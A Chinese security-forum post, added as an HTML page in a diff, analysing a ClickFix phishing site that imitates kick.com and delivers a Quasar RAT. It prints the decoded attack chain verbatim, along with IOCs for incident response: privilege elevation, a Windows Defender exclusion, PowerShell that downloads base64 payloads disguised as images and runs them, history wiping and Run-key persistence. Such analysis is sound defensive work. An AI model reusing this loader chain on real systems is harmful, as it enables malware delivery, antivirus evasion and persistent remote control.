@@ -1,0 +1,275 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>【喜庆2025征文】一个Clickfix钓鱼网址行为分析</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>【喜庆2025征文】一个Clickfix钓鱼网址行为分析</h1>
+
+<div class="meta">
+
+作者：Haisenberg0x17
+
+<br>
+
+发布时间：2025-01-16 21:31:52
+
+<br>
+
+浏览：5048
+
+&nbsp;&nbsp;
+
+评论：15
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">【喜庆2025征文】一个Clickfix钓鱼网址行为分析</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2025-01-16 21:31:52</span>
+<span class="meta_comments"><a href="articles-73065.html#comments">15</a></span>
+                        <span class="meta_author"><a href="members-profile-16747.html" title="Haisenberg0x17" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Haisenberg0x17</a></span>
+                        <span class="meta_eyes">5048</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><strong>一、攻击主要特征</strong><br>
+模拟如 Google Meet 或 reCaptcha 等常用服务，诱导用户执行一系列操作，从而实现恶意代码的传播和执行。<br>
+IOC：https://kick[.]com[.]im/<br>
+模仿国外知名网站直播网站kick.com(类TWICH)。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620396d09309762228249.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620396d09309762228249.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162041e37a643fb6b9efe2.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162041e37a643fb6b9efe2.png" class="size-full visible animated" width="480px"></a></div><br>
+验证码处提示用户：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/250116204169f4af53bd52a6d3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/250116204169f4af53bd52a6d3.png" class="size-full visible animated" width="480px"></a></div><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620417e801689209e5b32.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620417e801689209e5b32.png" class="size-full visible animated" width="480px"></a></div><br>
+1. 攻击者设计的钓鱼页面，页面伪装成合法的服务界面。页面弹出虚假的验证码窗口。受害者点击该按钮时，触发页面内置的恶意 JavaScript 代码。代码为一段经过构造的 payload。<br>
+2. 引导受害者使用 Win + R +cmd 。<br>
+3. 页面会指示受害者按下 Ctrl + V&nbsp;&nbsp;。将之前复制的 payload 粘贴到CMD对话框中。<br>
+4. 受害者按下 Enter 键，这先前粘贴到“运行”对话框中的 payload 触发执行。 payload 是经过混淆的&nbsp;PowerShell&nbsp;命令，命令负责从服务器下载恶意脚本，并在系统中执行。此步骤关键，PowerShell&nbsp;命令将发挥作用。<br>
+查看网页源码发现：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620410e80c5c2484ade1d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620410e80c5c2484ade1d.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong>二、溯源分析</strong><br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162041b0bc3cc89cc950dc.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162041b0bc3cc89cc950dc.png" class="size-full visible animated" width="480px"></a></div><br>
+解码后：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620413560dda05a10ec0b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620413560dda05a10ec0b.png" class="size-full visible animated" width="480px"></a></div><br>
+解析：<br>
+-k&nbsp; &nbsp;&nbsp;&nbsp;忽略SSL证书验证错误。<br>
+-Ss&nbsp;&nbsp;-S出错时显示错误信息。&nbsp;&nbsp;-s 静默模式。<br>
+静默式启用CMD下载并执行下面脚本：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620412cac09ae7a7de9e3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620412cac09ae7a7de9e3.png" class="size-full visible animated" width="480px"></a></div><br>
+1.cmd&nbsp;&nbsp;(https://hcaptcha[.]ru/r)<br>
+解析：<div id="code0"><pre><code>powershell -w h -command ""</code></pre></div>隐藏式启动powershell<div id="code1"><pre><code>net session &gt;nul 2&gt;&amp;1<br>
+if %errorLevel% neq 0 (<br>
+&nbsp; &nbsp; echo Verifying press Yes...<br>
+&nbsp; &nbsp; PowerShell -Command "Start-Process -Verb RunAs -FilePath '%0'"<br>
+&nbsp; &nbsp; exit /b<br>
+)</code></pre></div>net session &gt;nul 2&gt;&amp;1：运行net session命令，该命令只有在以管理员权限运行时才会成功。将输出和错误重定向到nul（丢弃）。<br>
+if %errorLevel% neq 0：net session的退出代码不为0，表示当前没有管理员权限。若没有管理员权限：<br>
+1.echo Verifying press Yes...：需要提升权限。<br>
+2.PowerShell -Command "Start-Process -Verb RunAs -FilePath '%0'"：使用PowerShell的Start-Process命令以管理员权限重新运行当前脚本（%0表示当前脚本的路径）。<br>
+3.exit /b：退出当前脚本。<br>
+<br>
+base片段1：<div id="code2"><pre><code>powershell.exe -command "Add-MpPreference -ExclusionPath 'C:\'</code></pre></div>将C:\路径添加到Windows Defender的排除路径。<br>
+<br>
+base片段2：<div id="code3"><pre><code>$url = "https://i[.]imgur[.]com/files/ZhM6581KRA.jpg"<br>
+$path = "$env:APPDATA\OneDrive"<br>
+New-Item -ItemType Directory -Path $path -Force | Out-Null<br>
+Invoke-WebRequest -Uri $url -OutFile "$path\file.jpg"<br>
+$content = Get-Content "$path\file.jpg" -Raw<br>
+[IO.File]::WriteAllText("$path\CALR7LSn2MF3DvujZW9zDpWcZQSdYGeCpTAkcqMxBq.cmd", [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($content)))<br>
+Start-Process "$path\CALR7LSn2MF3DvujZW9zDpWcZQSdYGeCpTAkcqMxBq.cmd"</code></pre></div>$url = "https://i[.]imgur[.]com/files/ZhM6581KRA.jpg":定义变量 $url，存储目标文件的 URL 地址。<br>
+<br>
+$path = "$env:APPDATA\OneDrive":变量 $path，表示目标文件保存的目录路径。使用环境变量 $env:APPDATA，指向当前用户的应用程序数据目录（如 C:\Users\&lt;用户名&gt;\AppData\Roaming）。在此目录下创建子目录 OneDrive，用于存储下载的文件。<br>
+<br>
+New-Item -ItemType Directory -Path $path -Force | Out-Null:创建 $path 指定的目录（OneDrive）。<br>
+-Force&nbsp; &nbsp;如果目录已存在，不报错。<br>
+Out-Null 抑制输出信息。<br>
+<br>
+Invoke-WebRequest -Uri $url -OutFile "$path\file.jpg":<br>
+Invoke-WebRequest 下载 $url 指定的文件。<br>
+将下载的文件保存为 $path\file.jpg。<br>
+<br>
+$content = Get-Content "$path\file.jpg" -Raw:读取下载的文件，存储在 $content 变量中。<br>
+-Raw：将整个文件内容读取为单个字符串，而不是逐行读取。<br>
+<br>
+[IO.File]::WriteAllText("$path\CALR7LSn2MF3DvujZW9zDpWcZQSdYGeCpTAkcqMxBq.cmd", [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($content))):<br>
+将 $content（文件内容）视为 Base64 编码字符串。<br>
+使用 [Convert]::FromBase64String($content) 解码。将解码后的内容写入文件。<br>
+<br>
+$path\CALR7LSn2MF3DvujZW9zDpWcZQSdYGeCpTAkcqMxBq.cmd：写死路径。<br>
+<br>
+Start-Process "$path\CALR7LSn2MF3DvujZW9zDpWcZQSdYGeCpTAkcqMxBq.cmd": Start-Process 执行生成的 .cmd 文件。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/250116204164f5f537938a3398.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/250116204164f5f537938a3398.png" class="size-full visible animated" width="480px"></a></div><br>
+ZhM6581KRA.jpg<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162041f1f3f4eed9a7be06.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162041f1f3f4eed9a7be06.png" class="size-full visible animated" width="480px"></a></div><br>
+base片段1：<div id="code4"><pre><code>$url = "https://i[.]imgur[.]com/files/ytA6849TXs.jpg"<br>
+$path = "$env:APPDATA\OneDrive"<br>
+mkdir $path -Force | Out-Null<br>
+$b64File = "$path\OneDrive.jpg"<br>
+$exeFile = "$path\OneDrive.exe"<br>
+iwr $url -OutFile $b64File<br>
+[IO.File]::WriteAllBytes($exeFile, [Convert]::FromBase64String((gc $b64File -Raw)))</code></pre></div>Start-Process $exeFile<br>
+·&nbsp;&nbsp;下载文件并保存为 Base64 格式（OneDrive.jpg）。<br>
+·&nbsp;&nbsp;解码文件为 .exe 可执行文件（OneDrive.exe）。<br>
+·&nbsp;&nbsp;执行解码后的文件。<br>
+<br>
+base片段2：<div id="code5"><pre><code>Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU" -Name * -ErrorAction SilentlyContinue</code></pre></div>·&nbsp;&nbsp;清理注册表中 RunMRU（最近运行的命令）记录。<br>
+·&nbsp;&nbsp;清除痕迹，隐藏用户执行该脚本的记录。<br>
+<br>
+base片段3：<br>
+Set-Clipboard -Value " "<br>
+·&nbsp;&nbsp;清空剪贴板。<br>
+·&nbsp;&nbsp;可能用于隐藏已复制的数据。<br>
+<br>
+base片段4：<div id="code6"><pre><code>Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "OneDrive" -Value "$($env:APPDATA)\OneDrive\OneDrive.exe"</code></pre></div>·&nbsp;&nbsp;将下载的可执行文件添加到启动项（Run）。<br>
+·&nbsp;&nbsp;确保恶意程序在系统重启后继续运行。<br>
+ytA6849TXs.jpg<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162041bf8c24b59c52c606.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162041bf8c24b59c52c606.png" class="size-full visible animated" width="480px"></a></div><br>
+分析思路：<br>
+ytA6849TXs.jpg 图片内容为base64 编码后的数据，解码后保存。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162052658b66e86dea4e6a.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162052658b66e86dea4e6a.png" class="size-full visible animated" width="480px"></a></div><br>
+C# .Net 的程序，打开 DnSpy 进行分析。根据混淆及入口提示为Quasar的Client。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162052b066596149f41ad6.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162052b066596149f41ad6.png" class="size-full visible animated" width="480px"></a></div><br>
+第一步将混淆去除，使用 NETReactorSlayer ：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620525c93235b976c06e1.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620525c93235b976c06e1.png" class="size-full visible animated" width="480px"></a></div><br>
+解混淆后，方便观察。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/250116205208f820d4c5d5376c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/250116205208f820d4c5d5376c.png" class="size-full visible animated" width="480px"></a></div><br>
+Main 函数：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/250116205263482b9b8d31b98b.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/250116205263482b9b8d31b98b.png" class="size-full visible animated" width="480px"></a></div><br>
+窗口类class GForm()-&gt; OnLoad() 函数。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162052b2a2c7b0e5eb9127.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162052b2a2c7b0e5eb9127.png" class="size-full visible animated" width="480px"></a></div><br>
+GForm().method_1():<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620525444782bb27269fd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620525444782bb27269fd.png" class="size-full visible animated" width="480px"></a></div><br>
+GClass65.smethod_0():<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162052b8c0a2b180868584.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162052b8c0a2b180868584.png" class="size-full visible animated" width="480px"></a></div><br>
+class Class28：解析<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620575e323078f56bbde0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620575e323078f56bbde0.png" class="size-full visible animated" width="480px"></a></div><br>
+密钥派生函数System.Security.Cryptography.Rfc2898DeriveBytes（PBKDF2）（Password-Based Key Derivation Function 2）。从masterKey及 Class28.byte_2 （盐值）派生密钥 byte_0 及 byte_1。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620577441c65e5dd32b1e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620577441c65e5dd32b1e.png" class="size-full visible animated" width="480px"></a></div><br>
+先通过method_3 进行AES 解密，再通过method_3 BASE64 编码：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/2501162057c3b8ec44d6e0bc3e.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/2501162057c3b8ec44d6e0bc3e.png" class="size-full visible animated" width="480px"></a></div><br>
+将断点下到 GClass65.smethod_0() 对外联IP 及端口进行解密，解密内容包括一些证书信息<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/250116205786115248845f4f70.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/250116205786115248845f4f70.png" class="size-full visible animated" width="480px"></a></div><br>
+RAT版本信息，1.4.1，客户端唯一标识， 文件路径名 SubDir，日志文件路径名 wawa ，外联IP及端口：154.216.20.177:3671。<br>
+设置下载文件存储路径及日志路径，可知：<br>
+C:\Users\User\AppData\Roaming\wawa<br>
+C:\Users\User\AppData\Roaming\SubDir\Client.exe<br>
+应急排查时根据此路径及客户端名称进行判断。<br>
+从上面分析的过程上看，样本并未变种（密钥及salt值未改变），已获取到溯源需要的IP地址。依旧是Quasar 客户端生成的，后续客户端行为就不需要分析了。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2501/25011620578928c728f7705a3d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2501/25011620578928c728f7705a3d.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong>三、总结</strong><br>
+诱导用户输入指令，后续脚本自动化执行。后续攻击载荷达到远控效果。<br>
+<strong>四、IOC</strong><br>
+https://kick[.]com[.]im<br>
+https://hcaptcha[.]ru<br>
+https://i[.]imgur[.]com <br>
+154[.]216[.]20[.]177:3671<br>
+E116661977007C86DD1876393D7E6237<br>
+809F6BFA46A3D7AFEE3017E2CE4BF08B<br>
+12D41218490261E1C84B4396D531EBE0<br>
+钓鱼样本附件密码T00ls，仅供分析使用<br>
+<strong>五、参考资料</strong><br>
+mp.weixin.qq.com/s/TqusaFDQ24O9xE3e4AXzoQ<br>
+xz.aliyun.com/t/14073?time__1311=GqAxuDRD0D9D2GDlE%2Bt0%3DKKY5axkn7feD<br>
+<br>
+<br>
+<br>
+自评TCV:2</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/67/47_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-16747.html"><span>Haisenberg0x17</span></a><span class="posts">2篇文章</span><span class="posts">22篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
